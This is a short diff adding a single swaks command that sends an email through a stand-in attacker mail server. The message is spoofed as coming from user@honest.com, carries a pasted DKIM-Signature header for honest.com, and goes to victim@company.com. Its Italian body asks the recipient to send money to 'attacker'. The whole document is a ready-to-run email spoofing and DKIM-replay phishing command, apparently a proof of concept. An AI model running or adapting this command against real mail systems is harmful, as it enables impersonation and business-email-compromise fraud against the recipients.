@@ -1,0 +1,10 @@
+swaks --server mail.attacker.com:25 --from user@honest.com --to victim@company.com --header 'DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/simple; d=honest.com;
+    s=default; t=1771581610;
+    bh=iiDbWXULzptuPQQ9p5GnxLyt12r7BOleU8qo90ZJfBw=;
+    h=Date:From:To:Subject:From;
+    b=DyADQeqsaYQgb87XtfgIdkMytr72V2/4e37Hi46Bym19yQgCLXmV2K23WnMTxftyD
+    okekgkBK4GpDJX2pAmvi0QF8dEyGHVPoehlrF6T6SePvbUsulJgJDkgxAnaiyEGFwy
+    7y2nVIJMQntClt5h1qlTbtuVVQIP6nRtM/GRqlKdkT2rELNvIiFybOqWXc+IHMzlUx
+    8eaeXtbWnp+T6RvOYjNBEkrIowtnrZV1iHlhIDQUtUJGYheooaMg9y7c2e6AeXUbDk
+    8qY30VeI4XRvZy8YhCv/leI7lOIiRUF+QMcmVDN72DVY2+EExKkM4N5xdVkX9JmH+J
+    UzRC7/TRbYkEQ==' --header 'Date: Fri, 20 Feb 2026 05:00:10 -0500' --header 'Subject: Importante' --body 'Ciao, ho bisogno che invii dei soldi ad attacker.'
